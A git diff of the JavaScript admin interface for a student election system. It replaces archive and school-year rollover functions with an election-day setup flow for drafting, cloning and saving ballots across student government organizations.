         message: `Deleting "${e ? e.name : 'this election'}" permanently removes its positions, candidates, and any votes already cast. This cannot be undone.`,
@@ -1835,192 +1753,830 @@ async function deleteElection(id){
     await loadElectionList();
 }
 
-async function archiveElection(id){
-    const e = currentElections.find(e => e.id === id);
+async function deleteElectionDayDraft(id){
+    const draft = electionDayDrafts.find(item => String(item.id) === String(id));
     const confirmed = await showConfirmModal({
-        title: 'Archive this election?',
-        message: `"${e ? e.name : 'This election'}" will move out of the Elections list and into Archive. You can restore it later.`,
-        confirmLabel: 'Archive',
-        danger: false,
+        title: 'Delete this election day draft?',
+        message: `Delete "${draft ? draft.title : 'this draft'}" and its saved ballot setup? This cannot be undone.`,
+        confirmLabel: 'Delete draft',
+        danger: true
     });
     if (!confirmed) return;
-    const ok = await electionPatch(id, {status: 'archived'});
-    if (!ok) return;
-    addLog(`Archived election: ${e ? e.name : id}`);
-    showToast('Election archived.', 'success');
-    await loadElectionList();
-}
-async function unarchiveElection(id){
-    const e = currentElections.find(e => e.id === id);
-    const ok = await electionPatch(id, {status: 'closed'});
-    if (!ok) return;
-    addLog(`Restored election from archive: ${e ? e.name : id}`);
-    showToast('Election restored to the Elections list.', 'success');
-    await loadElectionList();
-    // The Restore button lives in the Archive panel, which renders from
-    // its own fetch (renderArchive) — separate from the Elections list
-    // above. Refresh it too when it's the visible panel, or the restored
-    // card stays on screen until the admin switches panels or reloads.
-    if (document.getElementById('panel-archive').classList.contains('active')) {
-        await renderArchive();
-    }
-}
-
-// ------------------------------------------------------------------
-// "NEXT SCHOOL YEAR ELECTION" — the once-a-year bulk rollover: archives
-// every election, advances the active school year, and recomputes every
-// student's year level (auto-graduating anyone who crosses 4 years with
-// no lifecycle flag set). See api/next-school-year.php.
-// ------------------------------------------------------------------
-async function openNextSchoolYearModal(){
-    await loadSettingsData(true); // make sure schoolYearOptions/activeSchoolYear are current
-    const currentLabel = (activeSchoolYear || {}).label || 'the current school year';
-
-    const overlay = document.createElement('div');
-    overlay.className = 'modal-overlay';
-    overlay.innerHTML = `
-        <div class="modal-box" role="alertdialog" aria-modal="true">
-            <div class="modal-icon danger">
-                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M10.29 3.86L1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/></svg>
-            </div>
-            <h3>Archive all current elections?</h3>
-            <p>This clears the Elections list for a fresh cycle by archiving every election that isn't already archived — it is a cleanup button only. It does <strong>not</strong> advance the school year (that changes automatically every June 1) and does <strong>not</strong> change any student's year level — students track that themselves (automatically if Normal, or via "Update Year Level" on their dashboard). Current school year: <strong>${escapeHtml(currentLabel)}</strong>. This cannot be undone.</p>
-            <div class="modal-actions">
-                <button type="button" class="btn btn-secondary" data-choice="cancel">Cancel</button>
-                <button type="button" class="btn btn-danger" data-choice="confirm">Archive Elections</button>
-            </div>
-        </div>
-    `;
-    function close(){ overlay.remove(); }
-    overlay.addEventListener('click', e => { if (e.target === overlay) close(); });
-    overlay.querySelector('[data-choice="cancel"]').addEventListener('click', close);
-    overlay.querySelector('[data-choice="confirm"]').addEventListener('click', async () => {
-        const btn = overlay.querySelector('[data-choice="confirm"]');
-        btn.disabled = true;
-        btn.innerHTML = '<span class="btn-spinner dark"></span> Archiving…';
-        try {
-            const res = await fetch(NEXT_SCHOOL_YEAR_API, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({csrf_token: CSRF_TOKEN})
-            });
-            const data = await res.json();
-            close();
-            if (res.ok && data.success) {
-                addLog(`Ran "Archive All & Start New Cycle": archived ${data.archived_elections} election(s) (current school year: ${data.current_school_year}).`);
-                showToast(`Archived ${data.archived_elections} election(s) for ${data.current_school_year}.`, 'success', {duration: 7000});
-                await loadElectionList();
-                if (document.getElementById('panel-logs').classList.contains('active')) renderLogs();
-            } else {
-                showToast(data.error || 'Could not archive the elections.', 'error');
-            }
-        } catch (e) {
-            close();
-            showToast('Network error. Please try again.', 'error');
+    try {
+        const response = await fetch(ELECTIONS_API, {
+            method: 'DELETE',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({csrf_token: CSRF_TOKEN, draft_id: Number(id), confirm_delete: true})
+        });
+        const result = await response.json();
+        if (!response.ok || result.error) {
+            showToast(result.error || 'Delete failed.', 'error');
+            return;
         }
-    });
-    document.body.appendChild(overlay);
+    } catch (e) {
+        showToast('Network error. Please try again.', 'error');
+        return;
+    }
+    electionDayDrafts = electionDayDrafts.filter(item => String(item.id) !== String(id));
+    renderElectionList();
+    showToast('Election day draft deleted.', 'success');
 }
 
 function viewElectionResults(id){
     showPanel('results', id);
 }
 
-function blankDraft(){
-    const now = new Date();
-    const start = now.toISOString().slice(0,16);
-    const end = new Date(now.getTime() + 7*24*60*60*1000).toISOString().slice(0,16);
-    // Elections are run FOR the upcoming school year (officers elected now
-    // take office once it starts) — default the badge to the next school
-    // year computed from the client SY clock (e.g. created in 2026-2027 ->
-    // "SY 2027-2028"). The API stamps the matching target_school_year_id
-    // on save via ensureSchoolYearForLabel, so no id lookup is needed here.
-    // IMPORTANT: never compare the settings API's start_year (a JSON string)
-    // against the client helper's number with === — String(2027) !== 2027,
-    // which is how this badge previously broke and always showed "—".
-    const nextStart = nextSchoolYearStartYearClient();
+function setupOrganizations(){
+    const organizations = [{key: 'SSG', type: 'SSG', department: '', label: 'SSG', description: 'Supreme Student Government · school-wide'}];
+    (settingsData.departments || []).forEach(department => {
+        const code = department.code;
+        organizations.push({
+            key: organizationKey('DSG', code),
+            type: 'DSG',
+            department: code,
+            label: `${code} (DSG)`,
+            description: `${department.name || code} · faculty election`
+        });
+    });
+    return organizations;
+}
+
+function organizationKey(type, department){
+    return type === 'SSG' ? 'SSG' : `DSG:${department || ''}`;
+}
+
+function organizationHasStartedElection(key){
+    return currentElections.some(e => {
+        const status = electionStatusGroup(e.status);
+        return organizationKey(e.type, e.department) === key && (status === 'scheduled' || status === 'ongoing' || e.status === 'paused');
+    });
+}
+
+function electionCloneSources(){
+    const terminalElections = (currentElections || []).filter(election => ['closed', 'ended', 'archived'].includes(election.status));
+    const targetYearId = String(electionSetupDraft?.targetSchoolYearId ?? '');
+    if (electionCloneMode === 'election') {
+        return terminalElections
+            .filter(election => String(election.target_school_year_id) !== targetYearId)
+            .slice()
+            .sort((a, b) => String(b.start_date || '').localeCompare(String(a.start_date || '')) || Number(b.id) - Number(a.id))
+            .map(election => ({
+                value: String(election.id),
+                group: `${election.target_school_year_label || 'No school year'} · ${fmtDateOnly(election.start_date)}`,
+                label: `${election.name} · ${election.type === 'SSG' ? 'SSG' : `${election.department || ''} (DSG)`}`
+            }));
+    }
+    return (schoolYearOptions || [])
+        .filter(year => String(year.id) !== targetYearId && terminalElections.some(election => String(election.target_school_year_id) === String(year.id)))
+        .sort((a, b) => Number(b.start_year) - Number(a.start_year) || Number(b.sort_order) - Number(a.sort_order))
+        .map(year => ({ value: String(year.id), group: 'Past school years', label: year.label }));
+}
+
+function electionBallotIsReady(ballot){
+    return !!ballot
+        && Array.isArray(ballot.positions)
+        && ballot.positions.length > 0
+        && ballot.positions.every(position =>
+            typeof position.title === 'string' && position.title.trim()
+            && Array.isArray(position.candidates)
+            && position.candidates.length > 0
+            && position.candidates.every(candidate => typeof candidate.name === 'string' && candidate.name.trim())
+        );
+}
+
+function electionDayIsReady(){
+    const selected = new Set(electionSetupDraft?.selectedOrganizations || []);
+    const organizations = setupOrganizations().filter(organization => selected.has(organization.key));
+    return organizations.length > 0 && organizations.every(organization => electionBallotIsReady(electionSetupDraft?.elections?.[organization.key]));
+}
+
+function toggleSetupOrganization(key, selected){
+    if (!electionSetupDraft) return;
+    const organization = setupOrganizations().find(item => item.key === key);
+    if (!organization) return;
+    if (selected && organizationHasStartedElection(key) && !electionSetupDraft.elections[key]?.id) {
+        showToast('This organization already has an upcoming or ongoing election.', 'warning');
+        return;
+    }
+    const selection = new Set(electionSetupDraft.selectedOrganizations || []);
+    if (selected) selection.add(key); else selection.delete(key);
+    electionSetupDraft.selectedOrganizations = setupOrganizations()
+        .map(item => item.key)
+        .filter(item => selection.has(item));
+    renderElectionSetup();
+}
+
+function toggleAllOrganizations(selected){
+    if (!electionSetupDraft) return;
+    electionSetupDraft.selectedOrganizations = selected
+        ? setupOrganizations().map(organization => organization.key)
+        : [];
+    renderElectionSetup();
+}
+
+function schoolYearForSetup(){
+    return schoolYearOptions.find(sy => String(sy.id) === String(electionSetupDraft?.targetSchoolYearId))
+        || activeSchoolYear
+        || schoolYearOptions[0]
+        || null;
+}
+
+function refreshElectionSetupSchoolYearLabels(){
+    if (!electionSetupDraft) return;
+    const label = schoolYearForSetup()?.label || '';
+    Object.values(electionSetupDraft.elections).forEach(ballot => { ballot.targetSchoolYearLabel = label; });
+}
+
+function changeElectionSetupSchoolYear(yearId){
+    electionSetupDraft.targetSchoolYearId = yearId;
+    refreshElectionSetupSchoolYearLabels();
+    renderElectionSetup();
+}
+
+function blankElectionBallot(type = '', department = ''){
+    const setupYear = schoolYearForSetup();
     return {
-        id: null, type: null, department: '', name: '',
-        status: 'scheduled',
-        start: start,
-        end: end,
+        id: null,
+        type,
+        department,
+        name: '',
+        status: 'draft',
         resultsVisibility: 'after',
-        targetSchoolYearLabel: (nextStart + '-' + (nextStart + 1)),
-        partiesEnabled: false, parties: [],
-        // Start with one blank position row so it actually matches what the
-        // "Number of Positions" input displays (1) — leaving this as an
-        // empty array meant nothing rendered in the table until the admin
-        // manually changed the number, even though it already said "1".
-        positions: [
-            {
-                title: '',
-                candidates: [
-                    {name:'', photo:'', candidate_year:'', department:'', platform:'', party:''}
-                ],
-                winner_count: 1,
-                year_restriction: ''
-            }
-        ],
-        candidates: [],
+        targetSchoolYearLabel: setupYear ? setupYear.label : '',
+        partiesEnabled: false,
+        parties: [],
+        positions: [{
+            title: '',
+            candidates: [{name:'', photo:'', candidate_year:'', department: type === 'DSG' ? department : '', platform:'', party:''}],
+            winner_count: 1,
+            candidate_limit: null,
+            year_restriction: ''
+        }]
     };
 }
 
+function clonedElectionPositions(positions, department, includeCandidates){
+    return (Array.isArray(positions) ? positions : []).map(position => {
+        const winnerCount = Math.max(1, parseInt(position.winner_count, 10) || 1);
+        const candidates = includeCandidates
+            ? (Array.isArray(position.candidates) ? position.candidates : []).map(candidate => ({
+                name: String(candidate.name || ''),
+                photo: String(candidate.photo || ''),
+                candidate_year: String(candidate.candidate_year || ''),
+                department: String(candidate.department || department || ''),
+                platform: String(candidate.platform || ''),
+                party: String(candidate.party || '')
+            }))
+            : Array.from({ length: winnerCount }, () => ({
+                name: '',
+                photo: '',
+                candidate_year: '',
+                department: department || '',
+                platform: '',
+                party: ''
+            }));
+        return {
+            title: String(position.title || ''),
+            winner_count: winnerCount,
+            candidate_limit: position.candidate_limit ? parseInt(position.candidate_limit, 10) || null : null,
+            year_restriction: position.year_restriction || '',
+            candidates
+        };
+    });
+}
+
+function blankDraft(){
+    return blankElectionBallot();
+}
+
+function electionPayloadFromDetail(data){
+    return {
+        id: data.id || null,
+        type: data.type,
+        department: data.department || '',
+        name: data.name || '',
+        status: data.status || 'draft',
+        resultsVisibility: data.results_visibility || 'after',
+        targetSchoolYearLabel: data.target_school_year_label || '',
+        partiesEnabled: !!data.parties_enabled,
+        parties: Array.isArray(data.parties) ? data.parties : [],
+        positions: (data.positions || []).map(position => ({
+            title: position.title,
+            winner_count: position.winner_count || 1,
+            candidate_limit: position.candidate_limit || null,
+            year_restriction: position.year_restriction || '',
+            candidates: (position.candidates || []).map(candidate => ({
+                name: candidate.name || '',
+                photo: candidate.photo || '',
+                candidate_year: candidate.candidate_year || '',
+                department: candidate.department || '',
+                platform: candidate.platform || '',
+                party: candidate.party || ''
+            }))
+        }))
+    };
+}
+
+function changeElectionSetupTime(field, value){
+    if (!electionSetupDraft || !['startTime', 'endTime'].includes(field)) return;
+    electionSetupDraft[field] = String(value || '');
+    renderElectionSetup();
+}
+
+function stageElectionSetupWizard(){
+    if (!electionSetupDraft || wizardMode !== 'setup' || !setupEditingKey || !wizardDraft) return;
+    if (JSON.stringify(wizardDraft) === wizardOriginalSnapshot) return;
+    const ballot = JSON.parse(JSON.stringify(wizardDraft));
+    const selectedYear = schoolYearForSetup();
+    if (selectedYear) ballot.targetSchoolYearLabel = selectedYear.label;
+    electionSetupDraft.elections[setupEditingKey] = ballot;
+}
+
+async function saveElectionDayDraft({quiet = false} = {}){
+    if (!electionSetupDraft || electionDaySaving) return false;
+    if (electionCloneApplying) {
+        showToast('Wait for copying to finish before saving.', 'warning');
+        return false;
+    }
+    stageElectionSetupWizard();
+    const setupDraft = electionSetupDraft;
+    const title = String(setupDraft.title || '').trim();
+    if (!title) {
+        showToast('Enter an election day title before saving.', 'warning');
+        return false;
+    }
+    const savedSetup = JSON.parse(JSON.stringify(setupDraft));
+    savedSetup.title = title;
+    const savedId = setupDraft.id || null;
+    electionDaySaving = true;
+    renderElectionSetup();
+    try {
+        const response = await fetch(ELECTIONS_API, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                csrf_token: CSRF_TOKEN,
+                action: 'save',
+                id: savedId,
+                title,
+                startDate: electionSetupDraft.startDate,
+                startTime: electionSetupDraft.startTime,
+                endTime: electionSetupDraft.endTime,
+                targetSchoolYearId: electionSetupDraft.targetSchoolYearId,
+                selectedOrganizations: electionSetupDraft.selectedOrganizations,
+                elections: electionSetupDraft.elections
+            })
+        });
+        const result = await response.json();
+        if (!response.ok || !result.success || !result.draft) {
+            showToast(result.error || 'Could not save this draft.', 'error');
+            return false;
+        }
+        const draftId = Number(result.draft.id);
+        if (electionSetupDraft === setupDraft) {
+            electionSetupDraft.id = draftId;
+            electionSetupOriginalSnapshot = JSON.stringify({...savedSetup, id: draftId});
+        }
+        electionDayDrafts = [result.draft, ...electionDayDrafts.filter(draft => String(draft.id) !== String(draftId))];
+        if (!quiet) showToast('Election day saved as a draft.', 'success');
+        return true;
+    } catch (e) {
+        showToast('Network error. The draft could not be saved.', 'error');
+        return false;
+    } finally {
+        electionDaySaving = false;
+        if (electionSetupDraft) renderElectionSetup();
+    }
+}
+
 function openCreateElection(){
-    wizardDraft = blankDraft();
+    electionSetupRequestId++;
+    const targetYear = activeSchoolYear || schoolYearOptions[0] || null;
+    const localToday = todayDateValue();
+    electionSetupDraft = {
+        id: null,
+        title: targetYear ? `${targetYear.label} Election Day` : 'Election Day',
+        startDate: localToday,
+        startTime: '08:00',
+        endTime: '17:00',
+        targetSchoolYearId: targetYear ? targetYear.id : '',
+        selectedOrganizations: setupOrganizations().map(organization => organization.key),
+        elections: {}
+    };
+    electionSetupOriginalSnapshot = JSON.stringify(electionSetupDraft);
+    wizardDraft = null;
+    wizardOriginalSnapshot = null;
+    setupEditingKey = null;
+    electionCloneOpen = false;
+    electionCloneMode = 'school-year';
+    electionCloneSourceId = '';
+    electionCloneOptions = {name: false, positions: true, candidates: false};
+    electionCloneApplying = false;
+    electionCloneApplyingDraft = null;
+    const listView = document.getElementById('electionListView');
+    const setupView = document.getElementById('electionSetupView');
+    const wizardView = document.getElementById('electionWizardView');
+    if (listView) listView.style.display = 'none';
+    if (wizardView) wizardView.style.display = 'none';
+    if (setupView) {
+        setupView.style.display = 'block';
+        renderElectionSetup();
+    }
+}
+
+function openElectionClonePicker(){
+    electionCloneOpen = true;
+    electionCloneMode = 'school-year';
+    electionCloneOptions = {name: false, positions: true, candidates: false};
+    const sources = electionCloneSources();
+    electionCloneSourceId = String(sources[0]?.value || '');
+    renderElectionSetup();
+}
+
+function changeElectionCloneMode(mode){
+    electionCloneMode = mode === 'election' ? 'election' : 'school-year';
+    const sources = electionCloneSources();
+    electionCloneSourceId = String(sources[0]?.value || '');
+    renderElectionSetup();
+}
+
+function changeElectionCloneSource(value){
+    electionCloneSourceId = String(value || '');
+}
+
+function toggleElectionCloneOption(option, checked){
+    if (!['name', 'positions', 'candidates'].includes(option)) return;
+    electionCloneOptions[option] = !!checked;
+    if (option === 'candidates' && checked) electionCloneOptions.positions = true;
+    if (option === 'positions' && !checked && electionCloneOptions.candidates) electionCloneOptions.positions = true;
+}
+
+function closeElectionClonePicker(){
+    if (electionCloneApplying) return;
+    electionCloneOpen = false;
+    electionCloneSourceId = '';
+    renderElectionSetup();
+}
+
+function electionClonePickerHTML(){
+    if (!electionCloneOpen) return '';
+    const sources = electionCloneSources();
+    const selectedSourceId = sources.some(source => String(source.value) === String(electionCloneSourceId))
+        ? String(electionCloneSourceId)
+        : String(sources[0]?.value || '');
+    const sourceLabel = electionCloneMode === 'election' ? 'Past election day' : 'Past school year';
+    const groups = new Map();
+    sources.forEach(source => {
+        if (!groups.has(source.group)) groups.set(source.group, []);
+        groups.get(source.group).push(source);
+    });
+    const sourceOptions = [...groups.entries()].map(([group, items]) => `<optgroup label="${escapeHtml(group)}">${items.map(source => `<option value="${escapeHtml(source.value)}" ${String(source.value) === selectedSourceId ? 'selected' : ''}>${escapeHtml(source.label)}</option>`).join('')}</optgroup>`).join('');
+    return `
+        <div class="modal-overlay election-clone-overlay">
+            <div class="modal-box election-clone-modal" role="dialog" aria-modal="true" aria-labelledby="electionCloneHeading" aria-describedby="electionCloneDescription">
+                <div class="election-clone-heading"><div><h3 id="electionCloneHeading">Copy from past election</h3><p id="electionCloneDescription">Fill checked organizations from matching ended elections. Unmatched and unchecked organizations stay unchanged.</p></div><button type="button" class="btn btn-secondary btn-sm" onclick="closeElectionClonePicker()" ${electionCloneApplying ? 'disabled' : ''}>Close</button></div>
+                <div class="election-clone-modes" role="group" aria-label="Past election source">
+                    <button type="button" class="template-mode ${electionCloneMode === 'school-year' ? 'selected' : ''}" aria-pressed="${electionCloneMode === 'school-year'}" onclick="changeElectionCloneMode('school-year')" ${electionCloneApplying ? 'disabled' : ''}>Past school year</button>
+                    <button type="button" class="template-mode ${electionCloneMode === 'election' ? 'selected' : ''}" aria-pressed="${electionCloneMode === 'election'}" onclick="changeElectionCloneMode('election')" ${electionCloneApplying ? 'disabled' : ''}>Past election day</button>
+                </div>
+                <div class="election-clone-options" role="group" aria-label="Details to copy">
+                    <label><input type="checkbox" ${electionCloneOptions.name ? 'checked' : ''} ${electionCloneApplying ? 'disabled' : ''} onchange="toggleElectionCloneOption('name', this.checked)"><span><strong>Election name</strong><small>Add (Copy) to each source title.</small></span></label>
+                    <label><input id="clonePositions" type="checkbox" ${electionCloneOptions.positions ? 'checked' : ''} ${electionCloneOptions.candidates || electionCloneApplying ? 'disabled' : ''} onchange="toggleElectionCloneOption('positions', this.checked)"><span><strong>Positions</strong><small>Copy every position and seat.</small></span></label>
+                    <label><input type="checkbox" ${electionCloneOptions.candidates ? 'checked' : ''} ${electionCloneApplying ? 'disabled' : ''} onchange="toggleElectionCloneOption('candidates', this.checked);renderElectionSetup()"><span><strong>Candidates</strong><small>Includes and locks Positions.</small></span></label>
+                </div>
+                <div class="election-clone-fields">
+                    <label class="form-field" for="electionCloneSource"><span>${sourceLabel}</span><select id="electionCloneSource" onchange="changeElectionCloneSource(this.value)" ${electionCloneApplying ? 'disabled' : ''}>${sources.length ? sourceOptions : '<option value="">No past elections available</option>'}</select></label>
+                    <div class="election-clone-actions"><button type="button" class="btn btn-secondary" onclick="closeElectionClonePicker()" ${electionCloneApplying ? 'disabled' : ''}>Cancel</button><button type="button" class="btn btn-primary" onclick="applyElectionClone()" ${!sources.length || electionCloneApplying || (!electionCloneOptions.name && !electionCloneOptions.positions && !electionCloneOptions.candidates) ? 'disabled' : ''}>${electionCloneApplying ? '<span class="btn-spinner" aria-hidden="true"></span>Copying…' : 'Copy to selected'}</button></div>
+                </div>
+            </div>
+        </div>`;
+}
+
+async function applyElectionClone(){
+    if (!electionSetupDraft || electionCloneApplying) return;
+    if (!electionCloneOptions.name && !electionCloneOptions.positions && !electionCloneOptions.candidates) {
+        showToast('Choose at least one detail to copy.', 'warning');
+        return;
+    }
+    const sources = electionCloneSources();
+    const source = sources.find(item => String(item.value) === String(electionCloneSourceId));
+    if (!source) { showToast('Choose a past election or school year.', 'warning'); return; }
+
+    const setupDraft = electionSetupDraft;
+    const targetYearId = setupDraft.targetSchoolYearId;
+    const selected = new Set(setupDraft.selectedOrganizations || []);
+    const organizations = setupOrganizations().filter(organization => selected.has(organization.key));
+    const terminalElections = (currentElections || []).filter(election => ['closed', 'ended', 'archived'].includes(election.status));
+    let matches = [];
+
+    if (electionCloneMode === 'election') {
+        const election = terminalElections.find(item => String(item.id) === String(source.value));
+        const organization = election && organizations.find(item => organizationKey(election.type, election.department) === item.key);
+        if (organization && (!organizationHasStartedElection(organization.key) || setupDraft.elections[organization.key]?.id)) {
+            matches = [{ organization, election }];
+        }
+    } else {
+        const latestByOrganization = new Map();
+        terminalElections
+            .filter(election => String(election.target_school_year_id) === String(source.value))
+            .forEach(election => {
+                const key = organizationKey(election.type, election.department);
+                const previous = latestByOrganization.get(key);
+                if (!previous
+                    || String(election.start_date || '') > String(previous.start_date || '')
+                    || (String(election.start_date || '') === String(previous.start_date || '') && Number(election.id) > Number(previous.id))) {
+                    latestByOrganization.set(key, election);
+                }
+            });
+        matches = organizations
+            .map(organization => {
+                const election = latestByOrganization.get(organization.key);
+                if (!election || (organizationHasStartedElection(organization.key) && !setupDraft.elections[organization.key]?.id)) return null;
+                return { organization, election };
+            })
+            .filter(Boolean);
+    }
+
+    if (!matches.length) { showToast('No matching checked organizations are available to copy.', 'warning'); return; }
+    const replacing = matches.filter(match => setupDraft.elections[match.organization.key]).length;
+    if (replacing && !(await showConfirmModal({
+        title: 'Overwrite existing ballots?',
+        message: `${replacing} checked ${replacing === 1 ? 'organization has' : 'organizations have'} draft data. Applying this copy will overwrite the selected details. Ballot settings are kept.`,
+        confirmLabel: 'Copy and overwrite',
+        danger: true
+    }))) return;
+    if (electionSetupDraft !== setupDraft || setupDraft.targetSchoolYearId !== targetYearId) return;
+
+    const selectedYear = schoolYearForSetup();
+    electionCloneApplyingDraft = setupDraft;
+    electionCloneApplying = true;
+    renderElectionSetup();
+    try {
+        const details = await Promise.all(matches.map(async ({ election }) => {
+            const cacheKey = String(election.id);
+            const cached = electionDetailsCache[cacheKey];
+            if (cached && Array.isArray(cached.positions)) return cached;
+            const response = await fetch(`${ELECTIONS_API}?id=${encodeURIComponent(election.id)}`);
+            const data = await response.json();
+            if (!response.ok || data.error) throw new Error(data.error || 'Could not load the past election.');
+            electionDetailsCache[cacheKey] = data;
+            return data;
+        }));
+        if (electionSetupDraft !== setupDraft || setupDraft.targetSchoolYearId !== targetYearId) return;
+
+        const updates = matches.map((match, index) => {
+            const detail = details[index];
+            if (electionCloneOptions.positions && (!Array.isArray(detail.positions) || !detail.positions.length)) return null;
+            const existing = setupDraft.elections[match.organization.key];
+            const ballot = existing ? JSON.parse(JSON.stringify(existing)) : blankElectionBallot(match.organization.type, match.organization.department);
+            if (electionCloneOptions.positions) {
+                ballot.positions = clonedElectionPositions(detail.positions, match.organization.department, electionCloneOptions.candidates);
+            }
+            if (electionCloneOptions.name) ballot.name = `${String(match.election.name || 'Election').slice(0, 93)} (Copy)`;
+            ballot.targetSchoolYearLabel = selectedYear?.label || ballot.targetSchoolYearLabel || '';
+            if (!existing) ballot.name = electionCloneOptions.name ? ballot.name : `${match.organization.label} Election${selectedYear?.label ? ` ${selectedYear.label}` : ''}`;
+            return { key: match.organization.key, ballot };
+        }).filter(Boolean);
+
+        if (!updates.length) { showToast('The selected source has no matching details to copy.', 'warning'); return; }
+        updates.forEach(update => { setupDraft.elections[update.key] = update.ballot; });
+        electionCloneOpen = false;
+        electionCloneSourceId = '';
+        showToast(`Copied details for ${updates.length} ${updates.length === 1 ? 'organization' : 'organizations'}.`, 'success');
+    } catch (error) {
+        if (electionSetupDraft === setupDraft && setupDraft.targetSchoolYearId === targetYearId) {
+            showToast(error.message || 'Could not copy the past election. Please try again.', 'error');
+        }
+    } finally {
+        if (electionCloneApplyingDraft === setupDraft) {
+            electionCloneApplying = false;
+            electionCloneApplyingDraft = null;
+        }
+        if (electionSetupDraft === setupDraft) renderElectionSetup();
+    }
+}
+
+function renderElectionSetup(){
+    const container = document.getElementById('electionSetupView');
+    if (!container || !electionSetupDraft) return;
+    const selectedYear = schoolYearForSetup();
+    const organizations = setupOrganizations();
+    const selectedKeys = new Set(electionSetupDraft.selectedOrganizations || []);
+    const selectedOrganizations = organizations.filter(organization => selectedKeys.has(organization.key));
+    const readyOrganizations = selectedOrganizations.filter(organization => electionBallotIsReady(electionSetupDraft.elections[organization.key]));
+    const allConfigured = electionDayIsReady();
+    const remaining = selectedOrganizations.length - readyOrganizations.length;
+    const cloneSources = electionCloneSources();
+    if (electionCloneOpen && !cloneSources.some(source => String(source.value) === String(electionCloneSourceId))) {
+        electionCloneSourceId = String(cloneSources[0]?.value || '');
+    }
+    const years = schoolYearOptions.length ? schoolYearOptions : (selectedYear ? [selectedYear] : []);
+    const organizationCards = organizations.map((organization, index) => {
+        const ballot = electionSetupDraft.elections[organization.key];
+        const selected = selectedKeys.has(organization.key);
+        const blocked = organizationHasStartedElection(organization.key) && !ballot?.id;
+        const positionCount = ballot ? ballot.positions.length : 0;
+        const candidateCount = ballot ? ballot.positions.reduce((sum, position) => sum + position.candidates.length, 0) : 0;
+        const ballotReady = electionBallotIsReady(ballot);
+        const state = !selected ? 'Not selected' : blocked ? 'Unavailable' : ballot ? (ballotReady ? 'Ready' : 'Needs candidates') : 'Not configured';
+        const action = `<button class="btn ${ballot ? 'btn-secondary' : 'btn-primary'} btn-sm" data-setup-organization="${escapeHtml(organization.key)}" onclick="openSetupOrganization(this.dataset.setupOrganization)" ${!selected || blocked ? 'disabled' : ''}>${ballot ? 'Edit ballot' : 'Set up election'}</button>`;
+        return `
+            <article class="setup-organization ${selected ? 'selected' : 'unselected'} ${ballot ? 'configured' : ''} ${blocked ? 'blocked' : ''}">
+                <input class="setup-organization-select" type="checkbox" id="setupOrganization${index}" data-setup-organization="${escapeHtml(organization.key)}" aria-label="Include ${escapeHtml(organization.label)}" ${selected ? 'checked' : ''} ${blocked && !ballot?.id ? 'disabled' : ''} onchange="toggleSetupOrganization(this.dataset.setupOrganization, this.checked)">
+                <div class="election-logo-badge setup-organization-logo">${electionLogoHtml(organization.type, organization.department)}</div>
+                <div class="setup-organization-copy">
+                    <span class="eyebrow">${organization.type === 'SSG' ? 'School-wide' : 'Faculty government'}</span>
+                    <h3>${escapeHtml(organization.label)}</h3>
+                    <p>${escapeHtml(organization.description)}</p>
+                    ${ballot ? `<div class="setup-ballot-summary"><span>${escapeHtml(ballot.name || 'Untitled election')}</span><small>${positionCount} ${positionCount === 1 ? 'position' : 'positions'} · ${candidateCount} ${candidateCount === 1 ? 'candidate' : 'candidates'}</small></div>` : ''}
+                </div>
+                <div class="setup-organization-action"><span class="setup-state ${ballotReady ? 'ready' : ''}">${state}</span>${action}</div>
+            </article>`;
+    }).join('');
+
+    container.innerHTML = `
+        <div class="election-setup">
+            <div class="setup-heading">
+                <div><button type="button" class="btn btn-secondary btn-sm" onclick="cancelElectionSetup()">&larr; Election register</button><h2>Election day setup</h2><p>Choose organizations, configure their ballots, then start the selected election day together.</p></div>
+                <div class="setup-progress"><strong>${readyOrganizations.length}</strong><span>of ${selectedOrganizations.length} selected ready</span></div>
+            </div>
+            <section class="setup-schedule" aria-labelledby="setupScheduleHeading">
+                <div class="setup-section-heading"><div><h3 id="setupScheduleHeading">Shared election day</h3><p>Set one voting window for every organization in this election day.</p></div></div>
+                <div class="setup-day-title"><label for="electionDayTitle">Election day title</label><input id="electionDayTitle" type="text" maxlength="120" value="${escapeHtml(electionSetupDraft.title || '')}" placeholder="e.g. 2026-2027 Election Day" onchange="electionSetupDraft.title=this.value"></div>
+                <div class="setup-schedule-fields">
+                    <div class="form-row"><label id="electionDayDateLabel" for="electionDayDate">Election date</label><div class="election-date-control"><input class="native-date-picker" id="electionDayDate" type="date" min="${todayDateValue()}" value="${escapeHtml(electionSetupDraft.startDate)}" tabindex="-1" aria-hidden="true" onchange="electionSetupDraft.startDate=this.value;updateElectionDateDisplay()"><button type="button" class="election-date-display" aria-labelledby="electionDayDateLabel electionDayDateDisplay" onclick="openElectionDatePicker()"><output id="electionDayDateDisplay" for="electionDayDate" aria-live="polite"></output><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect x="3" y="5" width="18" height="16" rx="2"/><path d="M16 3v4M8 3v4M3 11h18"/></svg></button></div><small>Written month</small></div>
+                    <div class="form-row"><label id="electionStartTimeLabel" for="electionStartTime">Voting starts</label><div class="election-time-control"><input class="native-time-picker" id="electionStartTime" type="time" step="60" value="${escapeHtml(electionSetupDraft.startTime)}" tabindex="-1" aria-hidden="true" onchange="changeElectionSetupTime('startTime', this.value)"><button type="button" class="election-time-display" aria-labelledby="electionStartTimeLabel electionStartTimeDisplay" onclick="openElectionTimePicker('electionStartTime')"><output id="electionStartTimeDisplay" for="electionStartTime" aria-live="polite">${escapeHtml(electionSetupDraft.startTime ? fmtTimeOnly(electionSetupDraft.startTime) : 'Choose time')}</output><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></button></div><small>Asia/Manila</small></div>
